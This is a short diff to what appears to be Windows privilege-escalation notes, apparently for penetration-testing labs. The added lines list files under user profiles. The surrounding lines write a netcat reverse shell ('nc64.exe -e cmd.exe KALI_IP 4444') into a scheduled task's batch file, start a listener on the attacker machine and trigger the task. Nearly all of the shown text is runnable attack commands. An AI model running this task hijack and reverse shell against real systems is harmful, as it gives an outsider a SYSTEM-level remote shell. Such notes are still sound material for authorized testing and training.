@@ -49,6 +49,8 @@ echo C:\tools\nc64.exe -e cmd.exe KALI_IP 4444 > C:\tasks\schtask.bat
 nc -lvnp 4444 # kali
 schtasks /run /tn vulntask
 
+# List writable files and directories in user profiles
+Get-ChildItem -Path C:\Users -Recurse -ErrorAction SilentlyContinue -Force
 
 schtasks /query /fo LIST /v | findstr /i 'task name run as task to run'
 
